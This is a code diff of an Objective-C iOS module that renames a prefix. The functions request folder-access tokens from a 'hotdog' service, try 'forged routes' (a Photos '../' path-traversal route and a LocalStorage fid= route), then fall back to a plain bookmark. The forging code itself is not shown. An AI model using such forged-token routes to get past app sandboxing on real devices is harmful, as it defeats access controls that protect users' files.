-    if ([error hasPrefix:@"NSPOSIXErrorDomain"] && code == EPERM) return WQHotdogServiceRefusing;
-    return WQHotdogServiceUnknown;
+    if (code == -1001) return HDHotdogServiceNotAnswering;
+    if ([error hasPrefix:@"NSCocoaErrorDomain"] && (code == 4097 || code == 4099)) return HDHotdogServiceNotRunning;
+    if ([error hasPrefix:@"NSPOSIXErrorDomain"] && code == EPERM) return HDHotdogServiceRefusing;
+    return HDHotdogServiceUnknown;
 }
 
-BOOL wq_hotdog_available(void)
+BOOL hd_available(void)
 {
-    NSRecursiveLock *lock = wq_hd_lock();
+    NSRecursiveLock *lock = hd_lock();
     [lock lock];
     BOOL connected = gHDConnected;
     [lock unlock];
     if (connected) return YES;
     NSString *error = nil;
-    BOOL ok = wq_hd_connect(&error);
+    BOOL ok = hd_connect(&error);
     return ok;
 }
 
-int64_t wq_hotdog_token(NSString *path)
+int64_t hd_token(NSString *path)
 {
-    NSString *canonical = wq_hd_norm(path);
-    if (!wq_hotdog_supports(canonical)) return -1;
-    if (wq_hd_path_recently_failed(canonical)) return -4;
+    NSString *canonical = hd_norm(path);
+    if (!hd_supports(canonical)) return -1;
+    if (hd_path_recently_failed(canonical)) return -4;
 
     int64_t handle = -1;
     NSString *photosError = nil, *fidError = nil, *plainError = nil;
-    if (!wq_hd_connect(NULL)) {
-        wq_hd_note_failure(canonical);
+    if (!hd_connect(NULL)) {
+        hd_note_failure(canonical);
         return -2;
     }
     // The forged routes (Photos "../", LocalStorage fid=) need a carrier. The
@@ -1397,62 +1397,62 @@ int64_t wq_hotdog_token(NSString *path)
     // carrier at all, so it is always tried. Without a carrier, skip the
     // forged routes instead of failing each one per folder (a device log on
     // iOS 27.0.1 showed 1,154 such failures with Prefer hotd0g).
-    BOOL carrier = wq_hd_carrier(NULL, NULL);
+    BOOL carrier = hd_carrier(NULL, NULL);
     if (carrier) {
-        handle = wq_hd_try_photos(canonical, &photosError);
-        if (handle < 0) handle = wq_hd_try_fid(canonical, &fidError);
+        handle = hd_try_photos(canonical, &photosError);
+        if (handle < 0) handle = hd_try_fid(canonical, &fidError);
     } else {
         photosError = fidError = @"no carrier";
     }
-    if (handle < 0) handle = wq_hd_try_plain(canonical, &plainError);
+    if (handle < 0) handle = hd_try_plain(canonical, &plainError);
 
     if (handle >= 0) {
-        wq_hd_set_status([NSString stringWithFormat:@"active (%@)", canonical.lastPathComponent ?: canonical]);
+        hd_set_status([NSString stringWithFormat:@"active (%@)", canonical.lastPathComponent ?: canonical]);
         // A resolved-path mismatch is not fatal (the token can cover the
         // parent); the openable check above is what decides.
         // One line per folder buried the rest of the Log (1,430 of 1,462
         // lines on an iPad listing): log the first grant, then a count.
         static NSUInteger granted;
-        NSRecursiveLock *lock = wq_hd_lock();
+        NSRecursiveLock *lock = hd_lock();
         [lock lock];
         NSUInteger count = ++granted;
         [lock unlock];
         NSString *route = carrier ? @"" : @" (plain bookmark, no carrier)";
-        if (count == 1) wq_log(@"hotdog: granted %@%@", canonical, route);
-        else if (count % 500 == 0) wq_log(@"hotdog: %lu folders granted (latest %@%@)", (unsigned long)count, canonical, route);
+        if (count == 1) hd_log(@"hotdog: granted %@%@", canonical, route);
+        else if (count % 500 == 0) hd_log(@"hotdog: %lu folders granted (latest %@%@)", (unsigned long)count, canonical, route);
         return handle;
     }
-    wq_hd_note_failure(canonical);
+    hd_note_failure(canonical);
     NSString *detail = [NSString stringWithFormat:@"grant failed for %@ (photos=%@, fid=%@, plain=%@)",
                         canonical, photosError ?: @"skip", fidError ?: @"skip", plainError ?: @"skip"];
     if (!carrier) {
         // The same failure for every folder: log the first and then a count.
         static NSUInteger failedWithoutCarrier;
-        NSRecursiveLock *lock = wq_hd_lock();
+        NSRecursiveLock *lock = hd_lock();
         [lock lock];
         NSUInteger count = ++failedWithoutCarrier;
         [lock unlock];
-        wq_hd_set_status(@"no FileProvider carrier, and the plain bookmark route is refused on this iOS version; choose a folder under On My iPhone in hotd0g Local Setup");
-        if (count == 1) wq_log(@"hotdog: %@", detail);
-        else if (count % 500 == 0) wq_log(@"hotdog: %lu grants failed without a carrier (latest %@)", (unsigned long)count, canonical);
+        hd_set_status(@"no FileProvider carrier, and the plain bookmark route is refused on this iOS version; choose a folder under On My iPhone in hotd0g Local Setup");
+        if (count == 1) hd_log(@"hotdog: %@", detail);
+        else if (count % 500 == 0) hd_log(@"hotdog: %lu grants failed without a carrier (latest %@)", (unsigned long)count, canonical);
         return -4;
     }
-    wq_hd_set_status(detail);
-    wq_log(@"hotdog: %@", detail);
+    hd_set_status(detail);
+    hd_log(@"hotdog: %@", detail);
     return handle < 0 ? handle : -4;
 }
 
-NSArray<NSString *> *wq_hotdog_list_dir(NSString *path)
+NSArray<NSString *> *hd_list_dir(NSString *path)
 {
-    NSString *canonical = wq_hd_norm(path);
-    if (!wq_hotdog_supports(canonical)) return nil;
+    NSString *canonical = hd_norm(path);
+    if (!hd_supports(canonical)) return nil;
     int64_t handle = -1;
     DIR *dir = opendir(canonical.fileSystemRepresentation);
     if (!dir) {
-        handle = wq_hotdog_token(canonical);
+        handle = hd_token(canonical);
         if (handle < 0) return nil;
         dir = opendir(canonical.fileSystemRepresentation);
-        if (!dir) { wq_hd_release(handle); return nil; }
+        if (!dir) { hd_release(handle); return nil; }
     }
     NSMutableArray<NSString *> *names = [NSMutableArray array];
     struct dirent *entry;
@@ -1462,25 +1462,25 @@ NSArray<NSString *> *wq_hotdog_list_dir(NSString *path)
         if (name.length) [names addObject:name];
     }
     closedir(dir);
-    if (handle >= 0) wq_hd_release(handle);
-    return wq_hd_child_paths(canonical, names);
+    if (handle >= 0) hd_release(handle);
+    return hd_child_paths(canonical, names);
 }
 
 #else   // macOS / simulator: the regression fixtures only exercise the blob code.
 
-BOOL wq_hotdog_entitled(void) { return NO; }
+BOOL hd_entitled(void) { return NO; }
 
-BOOL wq_hotdog_available(void) { return NO; }
-BOOL wq_hotdog_service_refused(void) { return gHDServiceRefused; }
-WQHotdogServiceState wq_hotdog_probe_service(NSTimeInterval *seconds, NSString **detail)
+BOOL hd_available(void) { return NO; }
+BOOL hd_service_refused(void) { return gHDServiceRefused; }
+HDHotdogServiceState hd_probe_service(NSTimeInterval *seconds, NSString **detail)
 {
     if (seconds) *seconds = 0;
     if (detail) *detail = @"not on a device";
-    return WQHotdogServiceUnknown;
+    return HDHotdogServiceUnknown;
 }
 
-int64_t wq_hotdog_token(NSString *path) { (void)path; return -2; }
+int64_t hd_token(NSString *path) { (void)path; return -2; }
 
-NSArray<NSString *> *wq_hotdog_list_dir(NSString *path) { (void)path; return nil; }
+NSArray<NSString *> *hd_list_dir(NSString *path) { (void)path; return nil; }
 
 #endif
